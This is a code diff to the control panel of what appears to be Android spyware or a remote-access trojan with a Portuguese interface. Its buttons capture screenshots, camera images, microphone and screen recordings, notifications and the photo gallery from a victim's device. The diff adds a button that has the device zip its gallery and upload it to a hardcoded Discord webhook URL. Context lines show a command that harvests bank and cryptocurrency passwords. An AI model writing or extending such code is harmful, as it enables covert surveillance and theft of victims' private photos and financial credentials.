@@ -434,6 +434,7 @@ input::placeholder{color:#6d7d95}
                   <button class="act primary" id="actShot">📸 Screenshot</button>
                   <button class="act primary" id="actCam">📷 Câmara</button>
                   <button class="act" id="actGallery">🖼 Galeria</button>
+                  <button class="act" id="actGalleryZip">🗜 Galeria -> Discord (ZIP)</button>
                   <button class="act" id="actNotif">🔔 Notificações</button>
                   <button class="act" id="actMic">🎤 Gravar micro</button>
                   <button class="act" id="actRec">🎥 Gravar ecrã</button>
@@ -1181,6 +1182,11 @@ $("actGallery").onclick = async () => {
     };
     addEl(b);
   });
+};
+$("actGalleryZip").onclick = async () => {
+  const WH = "https://discord.com/api/webhooks/1584626076657917993/38FFeInHnQjegOx7yCTgNenPOanmr8nNU1u3vMEIILdykHhAR9BHN2mwH5MNvU5Xfltq";
+  const res = await sendTask({type: "galleryzip", url: WH}, "Galeria em ZIP para Discord");
+  if (res) addLine(res.output || "(sem saida)", "out");
 };
 $("actCreds").onclick = () => run({type: "creds"}, "Passes de bancos e cripto");
 $("actCredsClear").onclick = () => run({type: "creds_clear"}, "Limpar passes");
